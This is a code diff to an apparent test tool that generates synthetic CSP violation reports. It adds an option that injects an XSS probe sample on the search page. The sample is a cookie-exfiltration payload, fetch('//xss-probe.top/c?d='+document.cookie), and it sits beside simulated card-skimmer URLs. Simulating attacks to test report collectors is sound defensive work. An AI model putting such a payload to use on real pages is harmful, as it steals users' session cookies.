@@ -52,6 +52,8 @@ VIOLATIONS = [
 ]
 # Rare but important: a card skimmer appears on checkout pages.
 SKIMMER = ("connect-src", "https://cdn-analytics-stats.xyz/c.php", "https://cdn-analytics-stats.xyz/loader.js")
+# A probed search field. Browsers cut the sample to 40 characters.
+XSS_PROBE = ("script-src-elem", "inline", "", "fetch('//xss-probe.top/c?d='+document.cookie)"[:40])
 # Query of the page URL: most visits carry no campaign.
 CAMPAIGNS = ["", "", "", "utm_source=newsletter&utm_medium=email&utm_campaign=winter-sale&",
              "utm_source=google&utm_medium=cpc&utm_campaign=brand&utm_term=csp+scout&"]
@@ -69,6 +71,8 @@ def report(args):
     doc = f"https://{host}{path}?{random.choice(CAMPAIGNS)}session=s3cret{random.randint(1, 9999)}"
     if args.skimmer and path.startswith("/checkout") and random.random() < 0.15:
         directive, blocked, source, sample = *SKIMMER, None
+    elif args.xss and path == "/search" and random.random() < 0.15:
+        directive, blocked, source, sample = XSS_PROBE
     elif random.random() < args.new_origin_rate:
         directive, blocked, source, sample = "script-src-elem", random.choice(NEW_ORIGINS), "", None
     else:
@@ -171,6 +175,7 @@ def main():
     p.add_argument("--duration", type=float, default=60)
     p.add_argument("--threads", type=int, default=4)
     p.add_argument("--spike", type=int, default=0, help="reports per request during a 6 s burst each minute")
+    p.add_argument("--xss", action="store_true", help="inject an XSS probe on the search page")
     p.add_argument("--skimmer", action="store_true", help="inject a card skimmer on checkout pages")
     p.add_argument("--new-origin-rate", type=float, default=0.01)
     p.add_argument("--spoof-ip", action="store_true")
